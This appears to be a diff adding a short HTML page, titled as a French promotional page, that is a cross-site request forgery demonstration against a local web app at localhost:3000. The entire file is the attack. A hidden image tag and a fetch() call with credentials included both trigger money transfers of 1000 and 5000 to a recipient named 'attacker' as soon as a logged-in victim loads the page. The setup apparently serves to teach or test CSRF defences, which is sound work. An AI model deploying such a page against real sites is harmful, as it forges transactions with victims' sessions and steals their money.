@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html>
+<body>
+<h3>Page promotionnelle</h3>
+<img src="http://localhost:3000/transfer?to=attacker&amount=1000"
+style="display:none">
+<script>
+fetch('http://localhost:3000/transfer?to=attacker&amount=5000', {
+credentials: 'include'
+});
+</script>
+</body>
+</html>
